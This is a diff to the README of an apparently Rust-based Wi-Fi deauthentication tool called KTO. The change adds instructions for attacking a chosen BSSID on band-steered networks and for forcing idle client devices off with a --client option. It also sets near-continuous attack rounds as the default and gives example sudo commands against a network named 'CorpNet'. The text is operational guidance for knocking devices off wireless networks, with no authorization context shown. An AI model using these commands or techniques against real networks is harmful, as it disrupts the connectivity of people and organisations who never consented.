@@ -60,11 +60,28 @@ it, KTO switches the interface to monitor on start and back to managed on exit.
 If you don't pass `-c`, it sweeps the common 2.4 and 5 GHz channels to find the
 target, then locks onto its channel.
 
+Many home routers advertise one SSID from two radios (2.4 GHz WPA2 and 5 GHz
+WPA3, different BSSIDs) for band steering. KTO surveys every BSSID that carries
+the SSID and, when more than one shows up, lists them with band and security and
+asks which to attack. Pick the one your target device is actually on, or name it
+up front with `-b`/`--bssid`. This matters: a client on the 5 GHz WPA3 BSSID
+won't drop if you attack the 2.4 GHz WPA2 clone.
+
+KTO only deauths clients it has seen transmit, so an idle device may never show
+up on its own. If a specific device won't drop while others do, name it with
+`--client <MAC>`; KTO will then hit it every round regardless. Check three
+things: it's on the BSSID/band you're attacking, its MAC is the one you expect,
+and, for the rare NIC that ignores deauth, try `--all-vectors` (which adds the
+channel-switch and reassociation vectors even on plain WPA2).
+
 More examples:
 
 ```
 # already in monitor mode, lock to a known channel
 sudo ./target/release/kto -i wlan0mon -t "CorpNet" -c 6
+
+# band-steered SSID: target the exact AP the device is on
+sudo ./target/release/kto -i wlan0mon -t "CorpNet" -b 62:a6:dd:6d:0a:24
 
 # spare your own devices
 sudo ./target/release/kto -i wlan0 -t "CorpNet" --auto-monitor -w AA:BB:CC:DD:EE:FF
@@ -82,11 +99,13 @@ sudo ./target/release/kto -i wlan0mon -t "CorpNet" --all-vectors
 |------|---------|-------------|
 | `-i`, `--interface` | required | Wireless interface |
 | `-t`, `--target` | required | Target SSID |
+| `-b`, `--bssid` | auto | Target one AP by BSSID (band-steered / multi-AP SSIDs) |
 | `-c`, `--channel` | auto | Lock to a channel, skip the discovery sweep |
+| `--client` | none | Always target these MACs, even if idle/unseen |
 | `-w`, `--whitelist` | none | Comma-separated MACs to spare |
 | `--whitelist-file` | none | File of MACs to spare, one per line (`#` comments) |
 | `-n`, `--count` | 8 | Frames per burst, per vector |
-| `-s`, `--sleep` | 1.0 | Seconds between attack rounds |
+| `-s`, `--sleep` | 0.05 | Seconds between attack rounds (small = continuous; raise to throttle) |
 | `--reason` | 7 | Deauth reason code (1 unspecified, 4 inactivity, 7 class-3) |
 | `--broadcast` | off | Also send broadcast deauth on non-PMF networks |
 | `--scan-only` | off | Discover clients, send nothing |
